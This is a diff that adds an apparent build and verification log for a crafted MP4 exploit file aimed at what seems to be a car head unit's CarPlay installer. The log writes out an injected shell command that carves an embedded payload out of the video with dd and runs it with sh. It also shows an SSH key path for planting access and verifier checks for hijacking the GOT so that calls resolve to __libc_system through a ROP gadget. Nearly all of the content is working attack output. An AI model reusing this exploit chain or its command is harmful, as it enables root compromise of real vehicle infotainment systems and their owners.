@@ -1,0 +1,22 @@
+=== build (payload-first, pre-frames=0) ===
+wrote $WORKSPACE/re/car26-flic/p-first.mp4 (16540 bytes) exploit=w1-cmd
+  command (120 chars): f=$(find "/media" -name "p.mp4"|head -1);[ -n "$f" ]&&dd if="$f" of=/tmp/b bs=1 skip=000532 2>/dev/null;sh /tmp/b "$f";#
+  pubkey=$HOME/.f31-carplay-installer/ssh/id_rsa.pub (380 chars)
+  boot_off=532 root_off=2366 bootstrap=1834 root_stage=14174
+  trailer=last FLX frame (frame size extended, not appended)
+
+=== static verifier ===
+PASS g_uri_unescape_string@got 0x1973ac re-armed to PLT0 0xb3728
+PASS fake strtab 0x198950 contains __libc_system
+PASS fake symbol table 0x198940 index 0 is a valid global FUNC symbol
+PASS fake versym 0x198968 index 0 is zero
+PASS reloc for PLT index 101 at 0x198960 is R_ARM_JUMP_SLOT -> g_uri_unescape_string@got
+PASS --expect-cmd is required for this mode
+PASS command stored at 0x197020 (121 bytes)
+PASS command ends before DT_HASH entry 0x19715c
+PASS _ZNKSs5c_strEv@got 0x1978b8 -> gadget 0xb4d84
+PASS payload contains payload writes
+VERIFY OK mode=fixed arm=g_uri_unescape_string n=101
+
+=== payload sha256 ===
+76925232956137b166d9e8ee7269724ddde8ab1b70d7477fd201a7ecb84b2896  re/car26-flic/p-first.mp4
